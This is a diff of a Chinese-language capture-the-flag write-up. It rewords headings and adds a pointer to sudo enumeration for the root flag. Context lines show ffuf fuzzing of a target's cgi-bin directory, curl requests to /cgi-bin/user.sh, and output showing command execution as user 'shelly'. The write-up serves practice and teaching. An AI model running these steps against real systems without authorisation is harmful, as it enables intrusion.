@@ -45,7 +45,7 @@ $ ffuf -w /usr/share/wordlists/dirb/common.txt:FUZZ -u "http://$TARGET_IP/FUZZ/"
 $ ffuf -w /usr/share/wordlists/dirb/small.txt:FUZZ -u "http://$TARGET_IP/cgi-bin/FUZZ.sh" -ic
 ~~~
 
-命中项为：
+关键结果摘录（仅列命中路径和 HTTP 状态）：
 
 ~~~text
 user    [Status: 200]
@@ -80,7 +80,7 @@ $ curl -i \
   "http://$TARGET_IP/cgi-bin/user.sh"
 ~~~
 
-响应正文应包含目标系统身份：
+目标响应中的身份字段摘录：
 
 ~~~text
 uid=1001(shelly)
@@ -104,7 +104,7 @@ $ curl -sS \
 TTP{...}
 ~~~
 
-TTP{...} 只是格式占位符；提交本次实例实际返回的值。本题到此结束。
+TTP{...} 只是格式占位符；提交本次实例实际返回的值。完成 User Flag 后，继续检查 sudo 授权并取得 Root Flag。
 
 ## 枚举 sudo 授权
 
